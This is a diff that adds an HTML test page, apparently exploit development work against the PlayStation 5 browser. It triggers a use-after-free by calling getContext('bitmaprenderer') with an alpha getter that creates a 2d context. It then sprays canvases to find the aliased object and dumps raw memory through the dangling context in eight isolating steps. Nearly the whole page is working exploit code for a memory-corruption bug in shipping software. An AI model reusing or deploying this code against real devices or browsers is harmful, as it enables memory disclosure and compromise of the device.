@@ -1,0 +1,259 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S23C</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<h2>S23C: Isolate Canvas UAF crash from S23B-D</h2>
+<p style="color:#f00">S23B-D crashed PS5 twice! Isolating exact crash point.</p>
+<button id="b1" onclick="step1()" style="font-size:22px;padding:10px 30px;background:#f00;color:#fff;border:none;margin:5px">1: UAF only</button>
+<button id="b2" onclick="step2()" style="font-size:22px;padding:10px 30px;background:#f80;color:#fff;border:none;margin:5px">2: UAF + spray</button>
+<button id="b3" onclick="step3()" style="font-size:22px;padding:10px 30px;background:#ff0;color:#000;border:none;margin:5px">3: UAF + read lw</button>
+<button id="b4" onclick="step4()" style="font-size:22px;padding:10px 30px;background:#0f0;color:#000;border:none;margin:5px">4: UAF + read nums</button>
+<button id="b5" onclick="step5()" style="font-size:22px;padding:10px 30px;background:#0ff;color:#000;border:none;margin:5px">5: UAF + lineDash</button>
+<button id="b6" onclick="step6()" style="font-size:22px;padding:10px 30px;background:#f0f;color:#fff;border:none;margin:5px">6: UAF + strings</button>
+<button id="b7" onclick="step7()" style="font-size:22px;padding:10px 30px;background:#888;color:#fff;border:none;margin:5px">7: UAF + getImageData</button>
+<button id="b8" onclick="step8()" style="font-size:22px;padding:10px 30px;background:#ff4444;color:#fff;border:none;margin:5px">8: Full D test</button>
+<div id="s" style="font-size:11px;margin-top:10px;white-space:pre;max-height:65vh;overflow-y:auto"></div>
+<script>
+function L(s){
+  s=String(s).replace(/[\x00-\x1f]/g,function(c){return '\\x'+('0'+c.charCodeAt(0).toString(16)).slice(-2);});
+  try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}
+  document.getElementById("s").textContent+=s+"\n";
+}
+function hex32(v){return ("00000000"+(v>>>0).toString(16)).slice(-8);}
+
+function setupUAF(){
+  L("setup: creating canvas");
+  var canvas=document.createElement("canvas");
+  canvas.width=64;canvas.height=64;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){
+    L("setup: alpha getter fired");
+    dCtx=canvas.getContext("2d");
+    L("setup: 2d context created");
+    return true;
+  }});
+  try{
+    L("setup: calling getContext bitmaprenderer");
+    canvas.getContext("bitmaprenderer",opts);
+    L("setup: bitmaprenderer done");
+  }catch(e){L("setup: bitmaprenderer err: "+e.message);}
+  if(!dCtx){L("setup: FAIL no dCtx");return null;}
+  L("setup: dCtx OK");
+  return {dCtx:dCtx, canvas:canvas};
+}
+
+function sprayAndFind(dCtx){
+  L("spray: starting 10 canvas spray");
+  var sprayCtxs=[];var sprayCanvases=[];
+  for(var i=0;i<10;i++){
+    var c=document.createElement("canvas");c.width=64;c.height=64;
+    var ctx=c.getContext("2d");ctx.lineWidth=8800+i;
+    sprayCtxs.push(ctx);sprayCanvases.push(c);
+    L("spray: ctx["+i+"] lw="+ctx.lineWidth);
+  }
+  L("spray: reading dCtx.lineWidth...");
+  var lw=dCtx.lineWidth;
+  L("spray: dCtx.lineWidth="+lw);
+  if(lw<8800||lw>=8810){L("spray: MISS");return null;}
+  var idx=lw-8800;
+  L("spray: HIT idx="+idx);
+  return {vCtx:sprayCtxs[idx],vCanvas:sprayCanvases[idx],idx:idx};
+}
+
+// Step 1: Just UAF, no spray
+function step1(){
+  L("=== STEP 1: UAF only ===");
+  var r=setupUAF();
+  if(!r) return;
+  L("step1: dCtx exists, type="+typeof r.dCtx);
+  L("=== STEP 1 DONE ===");
+}
+
+// Step 2: UAF + spray
+function step2(){
+  L("=== STEP 2: UAF + spray ===");
+  var r=setupUAF();
+  if(!r) return;
+  var s=sprayAndFind(r.dCtx);
+  if(!s) return;
+  L("step2: alias at idx="+s.idx);
+  L("=== STEP 2 DONE ===");
+}
+
+// Step 3: UAF + read lineWidth raw bytes
+function step3(){
+  L("=== STEP 3: UAF + read lineWidth ===");
+  var r=setupUAF();
+  if(!r) return;
+  var s=sprayAndFind(r.dCtx);
+  if(!s) return;
+  L("step3: reading lineWidth as float64...");
+  var val=r.dCtx.lineWidth;
+  L("step3: lineWidth="+val);
+  var buf=new ArrayBuffer(8);
+  new Float64Array(buf)[0]=val;
+  var u32=new Uint32Array(buf);
+  L("step3: raw="+hex32(u32[1])+hex32(u32[0]));
+  L("=== STEP 3 DONE ===");
+}
+
+// Step 4: UAF + read all numeric fields
+function step4(){
+  L("=== STEP 4: UAF + read numeric fields ===");
+  var r=setupUAF();
+  if(!r) return;
+  var s=sprayAndFind(r.dCtx);
+  if(!s) return;
+  var fields=["lineWidth","miterLimit","globalAlpha","shadowOffsetX","shadowOffsetY","shadowBlur","lineDashOffset"];
+  for(var fi=0;fi<fields.length;fi++){
+    L("step4: reading "+fields[fi]+"...");
+    try{
+      var val=r.dCtx[fields[fi]];
+      var buf=new ArrayBuffer(8);
+      new Float64Array(buf)[0]=val;
+      var u32=new Uint32Array(buf);
+      L("step4: "+fields[fi]+"="+val+" raw="+hex32(u32[1])+hex32(u32[0]));
+    }catch(e){L("step4: "+fields[fi]+" ERR: "+e.message);}
+  }
+  L("=== STEP 4 DONE ===");
+}
+
+// Step 5: UAF + setLineDash/getLineDash
+function step5(){
+  L("=== STEP 5: UAF + lineDash ===");
+  var r=setupUAF();
+  if(!r) return;
+  var s=sprayAndFind(r.dCtx);
+  if(!s) return;
+  L("step5: setLineDash on vCtx...");
+  s.vCtx.setLineDash([1.0, 2.0, 3.0, 4.0]);
+  L("step5: setLineDash done");
+  L("step5: getLineDash on dCtx...");
+  try{
+    var ld=r.dCtx.getLineDash();
+    L("step5: lineDash len="+ld.length);
+    for(var i=0;i<ld.length;i++){
+      var buf=new ArrayBuffer(8);
+      new Float64Array(buf)[0]=ld[i];
+      var u32=new Uint32Array(buf);
+      L("step5: dash["+i+"]="+ld[i]+" raw="+hex32(u32[1])+hex32(u32[0]));
+    }
+  }catch(e){L("step5: getLineDash ERR: "+e.message);}
+  L("=== STEP 5 DONE ===");
+}
+
+// Step 6: UAF + read string fields
+function step6(){
+  L("=== STEP 6: UAF + strings ===");
+  var r=setupUAF();
+  if(!r) return;
+  var s=sprayAndFind(r.dCtx);
+  if(!s) return;
+  var strFields=["fillStyle","strokeStyle","font","textAlign","textBaseline",
+                 "direction","lineCap","lineJoin","globalCompositeOperation","shadowColor"];
+  for(var si=0;si<strFields.length;si++){
+    L("step6: reading "+strFields[si]+"...");
+    try{
+      var sv=r.dCtx[strFields[si]];
+      L("step6: "+strFields[si]+"='"+String(sv).substring(0,100)+"'");
+    }catch(e){L("step6: "+strFields[si]+" ERR: "+e.message);}
+  }
+  L("=== STEP 6 DONE ===");
+}
+
+// Step 7: UAF + getImageData
+function step7(){
+  L("=== STEP 7: UAF + getImageData ===");
+  var r=setupUAF();
+  if(!r) return;
+  var s=sprayAndFind(r.dCtx);
+  if(!s) return;
+  L("step7: fillRect on vCtx...");
+  s.vCtx.fillStyle="#DEADBE";
+  s.vCtx.fillRect(0,0,1,1);
+  L("step7: fillRect done");
+  L("step7: getImageData on dCtx...");
+  try{
+    var imgd=r.dCtx.getImageData(0,0,4,4);
+    L("step7: OK len="+imgd.data.length);
+    var view32=new Uint32Array(imgd.data.buffer);
+    for(var i=0;i<Math.min(view32.length,16);i++){
+      L("step7: px32["+i+"]="+hex32(view32[i]));
+    }
+  }catch(e){L("step7: getImageData ERR: "+e.message);}
+  L("=== STEP 7 DONE ===");
+}
+
+// Step 8: Full D test (same as S23B-D)
+function step8(){
+  L("=== STEP 8: Full D (S23B-D replica) ===");
+  var r=setupUAF();
+  if(!r) return;
+  var s=sprayAndFind(r.dCtx);
+  if(!s) return;
+  var dCtx=r.dCtx;
+  var vCtx=s.vCtx;
+
+  // Numeric fields
+  L("step8: numeric fields...");
+  var numFields=["lineWidth","miterLimit","globalAlpha","shadowOffsetX","shadowOffsetY","shadowBlur","lineDashOffset"];
+  for(var fi=0;fi<numFields.length;fi++){
+    try{
+      var val=dCtx[numFields[fi]];
+      var buf=new ArrayBuffer(8);
+      new Float64Array(buf)[0]=val;
+      var u32=new Uint32Array(buf);
+      L("step8: "+numFields[fi]+"="+val+" raw="+hex32(u32[1])+hex32(u32[0]));
+    }catch(e){L("step8: "+numFields[fi]+" ERR: "+e.message);}
+  }
+
+  // LineDash
+  L("step8: lineDash...");
+  try{
+    vCtx.setLineDash([1,2,3,4,5,6,7,8]);
+    var ld=dCtx.getLineDash();
+    L("step8: dash len="+ld.length);
+    for(var i=0;i<ld.length;i++){
+      var buf=new ArrayBuffer(8);
+      new Float64Array(buf)[0]=ld[i];
+      var u32=new Uint32Array(buf);
+      L("step8: dash["+i+"]="+ld[i]+" raw="+hex32(u32[1])+hex32(u32[0]));
+    }
+  }catch(e){L("step8: dash ERR: "+e.message);}
+
+  // Strings
+  L("step8: strings...");
+  var strFields=["fillStyle","strokeStyle","font","textAlign","textBaseline","direction","lineCap","lineJoin","globalCompositeOperation","shadowColor","filter"];
+  for(var si=0;si<strFields.length;si++){
+    try{
+      var sv=dCtx[strFields[si]];
+      L("step8: "+strFields[si]+"='"+sv+"'");
+    }catch(e){L("step8: "+strFields[si]+" ERR: "+e.message);}
+  }
+
+  // Transform
+  L("step8: transform...");
+  try{
+    var xf=dCtx.getTransform();
+    L("step8: a="+xf.a+" b="+xf.b+" c="+xf.c+" d="+xf.d+" e="+xf.e+" f="+xf.f);
+  }catch(e){L("step8: transform ERR: "+e.message);}
+
+  // getImageData
+  L("step8: getImageData...");
+  try{
+    vCtx.fillStyle="#DEADBE";
+    vCtx.fillRect(0,0,1,1);
+    var imgd=dCtx.getImageData(0,0,4,4);
+    L("step8: imgdata len="+imgd.data.length);
+    var v32=new Uint32Array(imgd.data.buffer);
+    for(var i=0;i<Math.min(v32.length,16);i++){
+      L("step8: px["+i+"]="+hex32(v32[i]));
+    }
+  }catch(e){L("step8: getImageData ERR: "+e.message);}
+
+  L("=== STEP 8 DONE ===");
+}
+</script>
+</body>
+</html>
